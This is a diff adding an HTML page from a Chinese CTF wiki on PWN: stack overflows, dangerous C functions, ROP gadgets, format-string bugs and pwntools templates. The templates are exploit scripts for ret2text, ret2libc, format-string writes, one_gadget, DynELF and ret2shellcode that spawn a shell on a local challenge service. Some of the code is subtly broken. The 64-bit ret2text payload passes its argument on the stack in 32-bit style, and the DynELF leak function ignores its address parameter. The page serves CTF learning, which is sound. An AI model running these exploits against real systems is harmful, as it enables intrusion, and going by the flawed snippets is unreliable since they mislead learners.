@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Wiki · PWN</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body class="module-page">
+<div class="container module-page">
+  <h1 class="module-h1">🛡️ CTF Wiki <small>栈溢出 · ROP · 格式化字符串</small></h1>
+
+  <!-- ============ 模块十一：PWN ============ -->
+  <div class="category" id="cat-pwn">
+    <div class="category-title">⚙️ PWN <span class="cat-sub">栈溢出 · ROP · 格式化字符串</span></div>
+    <p style="margin-bottom:1rem;">参考资料：<a href="https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/stack-intro/" style="color:#79c0ff;" target="_blank" rel="noopener">ctf-wiki · 栈溢出</a> ｜ <a href="https://www.cnblogs.com/refrain-again/p/15001283.html" style="color:#79c0ff;" target="_blank" rel="noopener">ret2 系列教程</a></p>
+
+  <!-- ==================== 栈基础与保护 ==================== -->
+  <div class="section" id="pwn-base">
+    <h2>🏗️ 栈基础与保护 <span class="cmd">Stack &amp; Checksec</span></h2>
+    <div class="desc">理解栈的生长方向与栈帧结构是利用栈溢出的前提。</div>
+
+    <div class="sub-h3">🛡️ 查看文件信息</div>
+    <p>Kali 下查看保护信息：<code>checksec --file=xxxx</code></p>
+    <img class="doc-img" src="../images/image17.png" alt="checksec 输出">
+    <div class="img-caption">▲ checksec 查看保护机制</div>
+    <img class="doc-img" src="../images/image18.png" alt="文件信息">
+    <div class="img-caption">▲ ELF 文件信息</div>
+
+    <div class="sub-h3">📚 栈知识点</div>
+    <ul>
+      <li>程序运行前，操作系统或 RTOS 会为当前线程/任务划分一块连续的物理内存（例如 4KB），这就是"任务栈"。</li>
+      <li><strong>栈底（Stack Base）</strong>：这块内存的最高地址（一般栈向下生长）。</li>
+      <li><strong>栈顶（Stack Top）</strong>：这块内存的当前可用边界，由 SP 寄存器实时指向。</li>
+      <li>SP 的作用是作为动态内存分配的"游标"。当需要内存时，只需改变 SP 寄存器的值（加减一个数字），就瞬间完成了内存的"分配"或"释放"。</li>
+    </ul>
+    <div class="sub-h4">栈的生长方向</div>
+    <p>在绝大多数现代架构（ARM、x86、RISC-V）中，栈是向下生长的。即栈底在高地址，栈顶在低地址。因此，"分配"栈空间意味着减小 SP 的值，"释放"栈空间意味着增大 SP 的值。</p>
+    <div class="sub-h4">栈帧</div>
+    <p>栈帧是编译器为每个函数调用在栈上划分的一块逻辑区域。它包含了函数运行所需的所有上下文：局部变量、参数、返回地址和保存的寄存器。</p>
+    <div class="sub-h4">Heap 与 Stack</div>
+    <p>Heap 从低地址向高地址分配空间，Stack 从高地址向低地址分配空间。</p>
+    <img class="doc-img" src="../images/image19.png" alt="栈与堆内存布局">
+    <div class="img-caption">▲ 栈与堆的内存生长方向</div>
+  </div>
+
+  <!-- ==================== 常用危险函数 ==================== -->
+  <div class="section" id="pwn-func">
+    <h2>⚠️ 常用危险函数 <span class="cmd">Dangerous Functions</span></h2>
+    <div class="desc">这些函数不检查缓冲区边界，是栈溢出的常见成因。</div>
+    <table class="doc-table">
+      <thead><tr><th>函数</th><th>用法</th><th>漏洞利用</th></tr></thead>
+      <tbody>
+        <tr>
+          <td><code>gets()</code></td>
+          <td><code>char buffer[64]; gets(buffer);</code><br>从 stdin 读取一行，直到换行符或 EOF</td>
+          <td>完全不检查缓冲区大小，会一直读取直到遇到换行符</td>
+        </tr>
+        <tr>
+          <td><code>strcpy()</code></td>
+          <td><code>char dest[64]; char src[100]="very long..."; strcpy(dest, src);</code><br>如果 src 长度 &gt; 64，会溢出</td>
+          <td>复制字符串时不检查目标缓冲区大小；只根据源字符串的 \0 结束符判断复制长度；源字符串长度超过目标缓冲区时直接溢出</td>
+        </tr>
+        <tr>
+          <td><code>strcat()</code></td>
+          <td><code>char dest[64]="Hello "; char src[50]="World!"; strcat(dest, src);</code><br>如果 "Hello " + src &gt; 64，会溢出</td>
+          <td>不检查目标缓冲区剩余空间；从 dest 的末尾开始追加 src，可能溢出；常见于字符串拼接操作中</td>
+        </tr>
+        <tr>
+          <td><code>sprintf()</code></td>
+          <td><code>char buffer[64]; sprintf(buffer, "User ID: %d", user_id);</code><br>可能溢出</td>
+          <td>不检查输出缓冲区大小；格式化输出可能超过缓冲区长度；常见于字符串拼接和格式转换</td>
+        </tr>
+        <tr>
+          <td><code>scanf("%s")</code></td>
+          <td><code>char buffer[64]; scanf("%s", buffer);</code><br>读取字符串直到空白字符</td>
+          <td>%s 格式不限制输入长度；会读取直到空白字符（空格、换行等）；输入过长直接溢出</td>
+        </tr>
+        <tr>
+          <td><code>read()</code></td>
+          <td><code>char buffer[64]; read(fd, buffer, 100);</code><br>指定读取 100 字节，但缓冲区只有 64 字节</td>
+          <td>count 参数可能大于缓冲区大小；由程序员指定长度，容易出错；常见错误：从用户输入读取长度或计算错误</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- ==================== 32位调用链 ==================== -->
+  <div class="section" id="pwn-call32">
+    <h2>🕹️ 32位调用链 <span class="cmd">x86 ret2text</span></h2>
+    <div class="desc">32 位下函数参数通过栈传递，ret2text 的典型利用流程。</div>
+    <div class="sub-h3">（1）场景设定</div>
+    <img class="doc-img" src="../images/image20.png" alt="32位场景设定">
+    <div class="img-caption">▲ 32 位漏洞程序场景</div>
+    <div class="sub-h3">（2）执行流程</div>
+    <img class="doc-img" src="../images/image21.png" alt="32位执行流程">
+    <div class="img-caption">▲ 32 位执行流程</div>
+    <div class="sub-h3">（3）payload 构造</div>
+    <img class="doc-img" src="../images/image22.png" alt="32位payload">
+    <div class="img-caption">▲ 32 位 payload 构造</div>
+    <div class="sub-h3">（4）main 函数的栈帧</div>
+    <img class="doc-img" src="../images/image23.png" alt="32位栈帧">
+    <div class="img-caption">▲ 32 位 main 函数栈帧</div>
+  </div>
+
+  <!-- ==================== 64位调用链 ==================== -->
+  <div class="section" id="pwn-call64">
+    <h2>🎮 64位调用链 <span class="cmd">x86-64 ret2text</span></h2>
+    <div class="desc">64 位下需要先将函数的参数压入寄存器（不同于 32 位的全部入栈）。</div>
+    <div class="sub-h3">📐 参数映射</div>
+    <ul>
+      <li>前 6 个参数需要存寄存器：<code>RDI, RSI, RDX, RCX, R8, R9</code></li>
+      <li>第 7 个及以后：压栈</li>
+      <li>返回值：<code>RAX</code></li>
+    </ul>
+    <div class="sub-h3">（1）场景设定</div>
+    <img class="doc-img" src="../images/image20.png" alt="64位场景设定">
+    <div class="img-caption">▲ 64 位漏洞程序场景</div>
+    <div class="sub-h3">（2）参数映射</div>
+    <img class="doc-img" src="../images/image24.png" alt="64位参数映射">
+    <div class="img-caption">▲ 64 位参数映射</div>
+    <div class="sub-h3">（3）payload 构造</div>
+    <img class="doc-img" src="../images/image25.png" alt="64位payload">
+    <div class="img-caption">▲ 64 位 payload 构造</div>
+    <div class="sub-h3">（4）main 函数的栈帧</div>
+    <img class="doc-img" src="../images/image26.png" alt="64位栈帧">
+    <div class="img-caption">▲ 64 位 main 函数栈帧</div>
+
+    <div class="sub-h3">⚖️ 32 位与 64 位的区别</div>
+    <p>32 位的直接压栈，64 位的需要先将参数存入寄存器。</p>
+    <img class="doc-img" src="../images/image27.png" alt="32/64位对比">
+    <div class="img-caption">▲ 32 位与 64 位调用对比</div>
+  </div>
+
+  <!-- ==================== Gadget 构造 ==================== -->
+  <div class="section" id="pwn-gadget">
+    <h2>🧱 Gadget 构造 <span class="cmd">ROP</span></h2>
+    <div class="desc">查找文件中 RDI、RSI、RDX、RCX 的指令地址来构造 ROP 链。</div>
+    <pre>ROPgadget --binary ./vulnerable_binary --only "pop|ret" | grep "rdi"</pre>
+
+    <div class="sub-h3">🛠️ 常用 gadget</div>
+    <table class="doc-table">
+      <thead><tr><th>指令</th><th>解释</th><th>用法举例</th></tr></thead>
+      <tbody>
+        <tr><td><code>pop rdi; ret</code></td><td>将栈顶的值弹出到 rdi 寄存器中，然后返回到下一个地址</td><td>pop rdi; ret + /bin/sh 地址 + system 地址</td></tr>
+        <tr><td><code>pop rsi; ret</code></td><td>配合 rdi，第二个参数</td><td>第二个参数</td></tr>
+        <tr><td><code>pop rdx; ret</code></td><td>在某些 libc 版本（如 2.27 以下）中很难直接找到，经常需要用 pop rdx; pop rbx; ret 或 pop rdx; pop rcx; ret 替代（需要额外填充垃圾数据）</td><td>-</td></tr>
+        <tr><td><code>syscall</code></td><td>执行系统调用。通常配合前面的 pop 指令，将 rax 设为调用号（如 59 为 execve），rdi 设为路径指针，rsi/rdx 设为 0，然后执行 syscall</td><td>pop rax; ret + syscall</td></tr>
+        <tr><td><code>leave; ret</code></td><td>等价于 mov rsp, rbp; pop rbp; ret。当栈空间不足以布置长 ROP 链，或需要将栈劫持到已知地址（如 bss 段）时使用。需要配合控制 rbp 的值</td><td>-</td></tr>
+        <tr><td><code>xor rax, rax; ret</code></td><td>将 rax 清零。常用于系统调用前清空寄存器，或绕过某些需要特定返回值校验的逻辑</td><td>-</td></tr>
+        <tr><td><code>__libc_csu_init</code></td><td>位于二进制文件的 .text 段，不依赖 libc 版本。当找不到 pop rdx 或 pop rsi 时，利用该函数末尾的两段代码一次性控制 rbx, rbp, r12, r13, r14, r15，进而间接控制 rdx, rsi, edi</td><td>gadget1: pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret<br>gadget2: mov rdx, r15; mov rsi, r14; mov edi, r13d; call qword [r12+rbx*8]</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- ==================== 格式化字符串漏洞 ==================== -->
+  <div class="section" id="pwn-printf">
+    <h2>🖨️ printf 格式化字符串漏洞 <span class="cmd">Format String</span></h2>
+    <div class="desc">当 printf 的格式串由用户控制时，可泄露栈数据或向任意地址写值。</div>
+    <img class="doc-img" src="../images/image28.png" alt="格式化字符串漏洞">
+    <div class="img-caption">▲ 格式化字符串漏洞利用</div>
+    <p>在格式化字符串漏洞利用中，常用 <code>%p</code> 来泄露地址，使用 <code>%n</code> 来实现向指定地址写入数据（4 字节），还通常会使用 <code>%hn</code>（2 字节）、<code>%hhn</code>（1 字节）、<code>%lln</code>（8 字节）进行写入。</p>
+    <p><code>"%10$n"</code>：去第 10 个槽位（参数），取出里面的值，把这个取出来的值当作内存地址，向这个地址写入数据。<code>n</code> 写入的值 = 它前面所有普通字符 + 带宽度修饰符（如 <code>%xc</code>）输出的总字符数。</p>
+    <p><span class="tag-chip">[第五空间2019 决赛]PWN5</span></p>
+  </div>
+
+  <!-- ==================== pwntools 模板 ==================== -->
+  <div class="section" id="pwn-pwntools">
+    <h2>🧰 pwntools 模板 <span class="cmd">Python Exploit Framework</span></h2>
+    <div class="desc">CTF PWN 最常用的 Python 利用框架，封装 IO、shellcode、ROP、ELF 解析等。<code>pip install pwntools</code> 即可使用。</div>
+
+    <div class="sub-h3">⚙️ 常用模块</div>
+    <table class="doc-table">
+      <thead><tr><th>模块 / API</th><th>用途</th></tr></thead>
+      <tbody>
+        <tr><td><code>remote(host, port)</code></td><td>连接远程题目</td></tr>
+        <tr><td><code>process(./pwn)</code></td><td>本地启动进程调试</td></tr>
+        <tr><td><code>ELF(./pwn)</code></td><td>解析 ELF 文件，自动算 got / plt / symbols 偏移</td></tr>
+        <tr><td><code>p32 / p64 / u32 / u64</code></td><td>打包 / 解包整数（小端序）</td></tr>
+        <tr><td><code>send / sendline / recv / recvuntil</code></td><td>IO 收发</td></tr>
+        <tr><td><code>context.arch / log_level</code></td><td>设置架构与日志级别</td></tr>
+        <tr><td><code>ROP(elf)</code></td><td>自动构造 ROP 链</td></tr>
+        <tr><td><code>asm / disasm</code></td><td>汇编 / 反汇编</td></tr>
+        <tr><td><code>cyclic / cyclic_find</code></td><td>生成 / 定位溢出偏移</td></tr>
+        <tr><td><code>gdb.attach(p, 'b *main\nb *vuln\ncontinue')</code></td><td>gdb 调试附加进程</td></tr>
+      </tbody>
+    </table>
+
+    <div class="sub-h3">📦 基础模板（带详细注释）</div>
+<pre>from pwn import *
+
+# ===== 0. 全局配置 =====
+context.arch = 'amd64'        # i386 / amd64 / arm64
+context.log_level = 'debug'   # debug 看完整 IO，正式利用改 info
+context.terminal = ['tmux', 'splitw', '-h']  # 本地 gdb.attach 用
+
+# ===== 1. 选 remote 或 process =====
+# io = process('./pwn')                              # 本地
+io = remote('127.0.0.1', 9999)                       # 远程
+elf = ELF('./pwn')                                   # 解析 ELF
+# libc = ELF('./libc-2.31.so')                       # 题目给的 libc
+
+# ===== 2. 计算 payload =====
+# 2.1 溢出偏移（拿到段错误后用 cyclic_find 定位）
+payload = cyclic(200)
+io.sendline(payload)
+# io.wait()
+# core = io.corefile
+# offset = cyclic_find(core.read('RSP', 4))
+
+# 2.2 ret2text（system("/bin/sh")）
+bin_sh = next(elf.search(b'/bin/sh'))
+system_addr = elf.sym['system']
+offset = 0x20 + 8                                  # buf 大小 + rbp
+payload = b'A' * offset + p64(system_addr) + p64(0) + p64(bin_sh)
+
+# 2.3 ret2libc（先泄露 puts@got，再回找 system）
+def leak():
+    io.recvuntil(b'Hello: ')
+    payload = b'A' * offset + p64(elf.plt['puts']) + p64(elf.sym['main'])
+    io.sendline(payload)
+    leaked = u64(io.recvline().strip().ljust(8, b'\x00'))
+    log.info(f'puts@got = {hex(leaked)}')
+    return leaked
+
+# ===== 3. 交互 =====
+io.sendline(payload)
+io.interactive()
+</pre>
+
+    <div class="sub-h3">🎯 常见利用脚本片段</div>
+
+    <div class="sub-h4">① ROP 自动构造</div>
+<pre>from pwn import *
+elf = ELF('./pwn')
+rop = ROP(elf)
+# 自动找 pop rdi; ret
+pop_rdi = rop.find_gadget(['pop rdi', 'ret']).address
+ret = rop.find_gadget(['ret']).address   # 用于 16 字节栈对齐
+log.info(f'pop rdi = {hex(pop_rdi)}')
+</pre>
+
+    <div class="sub-h4">② 格式化字符串自动化利用（FmtStr）</div>
+<pre>from pwn import *
+io = remote('127.0.0.1', 9999)
+def fmt(payload):
+    io.sendline(payload)
+    return io.recv()
+# 自动探测偏移并构造 payload（类名是 FmtStr，不是 FmtStrAction）
+autofmt = FmtStr(execute_fmt=fmt, offset=10)
+autofmt.write(0x804a030, 0xdeadbeef)   # 向地址写值
+autofmt.execute_writes()
+</pre>
+
+    <div class="sub-h4">③ one_gadget 自动找 gadget</div>
+<pre># 命令行先：one_gadget libc-2.31.so
+# 然后选一个满足约束的地址：
+from pwn import *
+libc = ELF('./libc-2.31.so')
+one_gadget = libc.address + 0xe3afe   # 例：execve("/bin/sh", ...)
+payload = b'A' * offset + p64(one_gadget)
+</pre>
+
+    <div class="sub-h4">④ 攻击远程时本地 libc 与远程不同（DynELF 泄露）</div>
+<pre>from pwn import *
+io = remote('127.0.0.1', 9999)
+
+def leak(addr):
+    # 关键：leak 函数必须返回「从 addr 开始的内存内容」，
+    # 常用 %s 把 addr 当字符串指针打印，而不是用 %p（%p 只打印参数本身）
+    payload = b'AAAABBBB' + b'%' + str(10).encode() + b'$s'
+    io.sendline(payload)
+    data = io.recvuntil(b'DONE', drop=True)
+    # 上面的写法适用于「把待泄露地址放进栈上第 10 个参数槽」的场景
+    return data[:4]
+
+d = DynELF(leak, elf=ELF('./pwn'))
+system_addr = d.lookup('system', 'libc')
+log.info(f'remote system = {hex(system_addr)}')
+</pre>
+    <div class="note">💡 DynELF 的 leak(addr) 契约：入参是地址，返回值是该地址处的至少 1 字节（一般 4 字节）原始内容。用 <code>%s</code>（按指针取内容）或返回 puts@got 的方式实现，用 <code>%p</code> 是常见错误。</div>
+
+    <div class="sub-h4">⑤ gdb 调试附加（断点打在 vuln 函数）</div>
+<pre>from pwn import *
+io = process('./pwn')
+gdb.attach(io, '''
+b *vuln
+b *0x401234
+continue
+''')
+io.interactive()
+</pre>
+
+    <div class="sub-h4">⑥ 32 位 ret2shellcode（栈可执行）</div>
+<pre>from pwn import *
+context.arch = 'i386'
+io = remote('127.0.0.1', 9999)
+# buf 地址泄露后
+buf_addr = 0xffffd5c0
+shellcode = asm(shellcraft.sh())
+payload = shellcode + b'A' * (offset - len(shellcode)) + p32(buf_addr)
+io.sendline(payload)
+io.interactive()
+</pre>
+
+    <div class="warn">⚠️ pwntools 默认 <code>context.arch</code> 是 i386，做 64 位题务必 <code>context.arch='amd64'</code>，否则 p64 / ROP 全错。</div>
+    <div class="note">💡 完整教程参考：<a href="https://docs.pwntools.com/" target="_blank" rel="noopener" style="color:#79c0ff;">docs.pwntools.com</a> ｜ 配套命令：<code>checksec</code>、<code>one_gadget</code>、<code>ROPgadget</code>、<code>pwntools</code>。</div>
+  </div>
+
+  </div><!-- /category: PWN -->
+
+</div>
+<script src="../main.js"></script>
+</body>
+</html>
